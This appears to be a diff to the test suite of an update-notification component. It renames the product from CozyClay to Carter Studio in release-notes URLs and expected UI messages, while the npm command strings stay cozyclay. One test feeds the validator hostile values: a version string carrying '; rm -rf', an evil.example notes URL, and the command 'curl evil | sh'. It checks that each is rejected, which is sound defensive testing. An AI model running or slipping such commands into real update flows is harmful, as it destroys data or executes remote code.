@@ -22,7 +22,7 @@ import { readFileSync } from "node:fs";
 
 const body = (over = {}) => ({
 	enabled: true, current: "3.1.4", latest: "3.1.5", status: "outdated", kind: "global", canSelfUpdate: true, phase: "idle",
-	errorClass: null, durationMs: null, notesUrl: "https://github.com/HaD0Yun/CozyClay/releases/tag/v3.1.5", command: "npm install -g cozyclay@latest", ...over,
+	errorClass: null, durationMs: null, notesUrl: "https://github.com/VinceCarter12/Carter-Studio/releases/tag/v3.1.5", command: "npm install -g cozyclay@latest", ...over,
 });
 const info = (over) => normalizeUpdateInfo(body(over));
 const memoryStorage = (initial = {}) => {
@@ -75,7 +75,7 @@ const settle = async () => { for (let i = 0; i < 5; i += 1) await Promise.resolv
 	assert.deepEqual([behindOf("3.1.4", "3.2.0"), behindOf("2.0.2", "3.1.4"), behindOf("3.1.4", "3.1.9")], ["minor", "major", "patch"]);
 	const hostile = normalizeUpdateInfo(body({ latest: "3.1.5; rm -rf", notesUrl: "https://evil.example/v3.1.5", command: "curl evil | sh", kind: "weird", phase: "boom" }));
 	assert.deepEqual([hostile.latest, hostile.notesUrl, hostile.kind, hostile.phase, hostile.command], [null, null, "clone", "idle", "git pull"], "only closed values survive");
-	assert.equal(normalizeUpdateInfo(body({ notesUrl: "https://github.com/HaD0Yun/CozyClay/releases/tag/v9.9.9" })).notesUrl, null, "notes must name latest");
+	assert.equal(normalizeUpdateInfo(body({ notesUrl: "https://github.com/VinceCarter12/Carter-Studio/releases/tag/v9.9.9" })).notesUrl, null, "notes must name latest");
 	assert.equal(normalizeUpdateInfo("nope"), null);
 }
 console.log("PASS reducer: visible for outdated global/npx not dismissed; updating/restart/failed always; actions by kind and canSelfUpdate");
@@ -84,9 +84,9 @@ console.log("PASS reducer: visible for outdated global/npx not dismissed; updati
 {
 	const rows = [
 		// [name, body over, actions, command, text pattern]
-		["installer start", { kind: "npx", install: "npx", host: "installer", canSelfUpdate: false }, ["later"], null, /^Close CozyClay and open it again\./],
-		["desktop start", { kind: "npx", install: "npx", host: "desktop", canSelfUpdate: false }, ["later"], null, /^Close CozyClay and open it again\./],
-		["store start", { install: "other", host: "store", canSelfUpdate: false }, ["later"], null, /^Update CozyClay in the store you installed it from\./],
+		["installer start", { kind: "npx", install: "npx", host: "installer", canSelfUpdate: false }, ["later"], null, /^Close Carter Studio and open it again\./],
+		["desktop start", { kind: "npx", install: "npx", host: "desktop", canSelfUpdate: false }, ["later"], null, /^Close Carter Studio and open it again\./],
+		["store start", { install: "other", host: "store", canSelfUpdate: false }, ["later"], null, /^Update Carter Studio in the store you installed it from\./],
 		["npx from a terminal", { kind: "npx", install: "npx", host: "none", canSelfUpdate: false }, ["copy_command", "later"], "npx cozyclay@latest", /`npx cozyclay@latest`/],
 		["project-local install", { install: "local", canSelfUpdate: false }, ["copy_command", "later"], "npm update cozyclay", /installed in a project folder/],
 		["other runner", { install: "other", canSelfUpdate: false }, ["later"], null, /the way you installed it, with cozyclay@latest/],
@@ -624,7 +624,7 @@ console.log("PASS restart: one POST, every tab waits through failed fetches for 
 		for (const [id, timer] of [...pending]) if (timer.at <= clock) { pending.delete(id); timer.fn(); }
 		for (let i = 0; i < 4; i += 1) await new Promise((resolve) => setImmediate(resolve));
 	};
-	const waiting = { phase: "restart_needed", installed: "3.1.5", latest: "3.2.0", notesUrl: "https://github.com/HaD0Yun/CozyClay/releases/tag/v3.2.0", durationMs: 4000 };
+	const waiting = { phase: "restart_needed", installed: "3.1.5", latest: "3.2.0", notesUrl: "https://github.com/VinceCarter12/Carter-Studio/releases/tag/v3.2.0", durationMs: 4000 };
 	const launcher = { mode: "old" };
 	const fetchImpl = async (url) => {
 		if (url === RESTART_URL) { launcher.mode = "down"; return { ok: true, status: 202, json: async () => body(waiting) }; }
